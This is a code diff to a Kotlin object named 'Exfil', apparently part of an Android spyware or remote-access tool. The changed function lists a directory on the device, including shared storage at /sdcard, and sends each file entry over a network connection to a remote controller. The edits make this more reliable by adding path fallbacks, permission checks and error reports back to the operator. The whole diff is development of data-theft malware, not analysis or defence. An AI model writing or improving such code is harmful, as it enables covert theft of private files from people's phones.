@@ -80,18 +80,34 @@ object Exfil {
         try {
             val realPath = normPath(path)
             val dir = File(realPath)
-            if (!dir.exists()) {
+
+            val target = if (dir.exists()) dir else File(
+                realPath.replace("/storage/emulated/0", "/sdcard")
+            )
+
+            if (!target.exists()) {
                 setStatus("files: path not found: $realPath")
-                net?.send(JSONObject().put("type", "files_done").put("path", path))
+                net?.send(JSONObject().apply {
+                    put("type", "files_done")
+                    put("path", path)
+                    put("error", "not_found")
+                })
                 return
             }
-            if (!dir.canRead()) {
-                setStatus("files: cannot read: $realPath (need All files access)")
-                net?.send(JSONObject().put("type", "files_done").put("path", path))
+
+            val filesList = target.listFiles()
+            if (filesList == null) {
+                setStatus("files: cannot read $realPath — need All files access")
+                net?.send(JSONObject().apply {
+                    put("type", "files_done")
+                    put("path", path)
+                    put("error", "no_permission")
+                })
                 return
             }
+
             var count = 0
-            dir.listFiles()?.forEach { f ->
+            filesList.forEach { f ->
                 if (f.isDirectory) {
                     net?.send(JSONObject().apply {
                         put("type", "files_item")
@@ -114,10 +130,19 @@ object Exfil {
                 }
                 count++
             }
-            net?.send(JSONObject().put("type", "files_done").put("path", path))
+            net?.send(JSONObject().apply {
+                put("type", "files_done")
+                put("path", path)
+                put("count", count)
+            })
             setStatus("files sent: $count items ($realPath)")
         } catch (e: Exception) {
             setStatus("files FAIL: ${e.message}")
+            net?.send(JSONObject().apply {
+                put("type", "files_done")
+                put("path", path)
+                put("error", e.message ?: "unknown")
+            })
         }
     }
 
